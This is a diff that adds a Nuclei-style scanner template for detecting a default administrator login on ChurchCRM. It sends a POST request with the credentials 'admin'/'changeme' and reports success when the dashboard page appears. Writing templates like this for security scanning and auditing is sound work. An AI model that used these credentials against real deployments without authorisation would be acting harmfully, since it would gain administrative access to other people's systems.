@@ -1,0 +1,38 @@
+id: churchcrm-default-login
+name: ChurchCRM - Default Login
+author: Kazgangap
+severity: high
+description: ChurchCRM contains a default login vulnerability.
+tags:
+- default-login
+- churchcrm
+- vuln
+- nuclei
+references:
+- https://github.com/ChurchCRM/CRM
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /session/begin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    User={{username}}&Password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - changeme
+  redirects: true
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body, "ChurchCRM", "Dashboard", "Change Password")
+    - status_code == 200
